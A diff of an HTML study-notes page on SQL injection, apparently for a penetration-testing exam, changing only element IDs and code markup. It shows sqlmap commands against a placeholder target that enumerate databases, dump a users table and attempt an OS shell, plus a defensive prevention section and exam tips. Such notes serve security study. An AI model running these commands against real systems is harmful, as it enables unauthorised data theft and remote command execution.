@@ -1184,19 +1184,19 @@ becomes essential rather than optional.
 </div>
 </div>
 </div>
-<div id="outline-container-orgad6c649" class="outline-2">
-<h2 id="orgad6c649">Automation with sqlmap</h2>
-<div class="outline-text-2" id="text-orgad6c649">
+<div id="outline-container-org215492f" class="outline-2">
+<h2 id="org215492f">Automation with sqlmap</h2>
+<div class="outline-text-2" id="text-org215492f">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_671c2a1caf4b4706abe9ff029bca9f3b>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_4f53a054da684af4b16a08948b18302d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_671c2a1caf4b4706abe9ff029bca9f3b=document.querySelector('button[name=btn_671c2a1caf4b4706abe9ff029bca9f3b]');
-copyBtnbtn_671c2a1caf4b4706abe9ff029bca9f3b.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Basic test against a GET parameter\nsqlmap -u \"http://target.com/product?id=1\" --batch\n\n# Test a POST request captured from Burp\nsqlmap -r request.txt --batch\n\n# Once injection is confirmed, enumerate databases/tables/data\nsqlmap -u \"http://target.com/product?id=1\" --dbs\nsqlmap -u \"http://target.com/product?id=1\" -D targetdb --tables\nsqlmap -u \"http://target.com/product?id=1\" -D targetdb -T users --dump\n\n# Attempt OS command execution if DB privileges allow (MySQL: FILE priv, etc.)\nsqlmap -u \"http://target.com/product?id=1\" --os-shell\n`);copyBtnbtn_671c2a1caf4b4706abe9ff029bca9f3b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_671c2a1caf4b4706abe9ff029bca9f3b.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_4f53a054da684af4b16a08948b18302d=document.querySelector('button[name=btn_4f53a054da684af4b16a08948b18302d]');
+copyBtnbtn_4f53a054da684af4b16a08948b18302d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Basic test against a GET parameter\nsqlmap -u \"http://target.com/product?id=1\" --batch\n\n# Test a POST request captured from Burp\nsqlmap -r request.txt --batch\n\n# Once injection is confirmed, enumerate databases/tables/data\nsqlmap -u \"http://target.com/product?id=1\" --dbs\nsqlmap -u \"http://target.com/product?id=1\" -D targetdb --tables\nsqlmap -u \"http://target.com/product?id=1\" -D targetdb -T users --dump\n\n# Attempt OS command execution if DB privileges allow (MySQL: FILE priv, etc.)\nsqlmap -u \"http://target.com/product?id=1\" --os-shell\n`);copyBtnbtn_4f53a054da684af4b16a08948b18302d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_4f53a054da684af4b16a08948b18302d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Basic test against a GET parameter
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Basic test against a GET parameter
 </span>sqlmap -u <span style="color: var(--clr-string); background-color: var(--bg-string);">"http://target.com/product?id=1"</span> --batch
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Test a POST request captured from Burp
@@ -1209,13 +1209,13 @@ sqlmap -u <span style="color: var(--clr-string); background-color: var(--bg-stri
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Attempt OS command execution if DB privileges allow (MySQL: FILE priv, etc.)
 </span>sqlmap -u <span style="color: var(--clr-string); background-color: var(--bg-string);">"http://target.com/product?id=1"</span> --os-shell
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgd972de9" class="outline-2">
-<h2 id="orgd972de9">Prevention (Defensive)</h2>
-<div class="outline-text-2" id="text-orgd972de9">
+<div id="outline-container-org789ab91" class="outline-2">
+<h2 id="org789ab91">Prevention (Defensive)</h2>
+<div class="outline-text-2" id="text-org789ab91">
 <ul class="org-ul">
 <li><b>Parameterized Queries:</b> Using parameterized queries or prepared
 statements to isolate user input from the SQL query structure —
@@ -1237,9 +1237,9 @@ concatenate input internally rather than parameterizing it too</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-orgbcceb49" class="outline-2">
-<h2 id="orgbcceb49">Tips</h2>
-<div class="outline-text-2" id="text-orgbcceb49">
+<div id="outline-container-org9b7f786" class="outline-2">
+<h2 id="org9b7f786">Tips</h2>
+<div class="outline-text-2" id="text-org9b7f786">
 <ul class="org-ul">
 <li>On the exam, always attempt manual confirmation (single quote,
 boolean true/false comparison) before reaching for sqlmap —
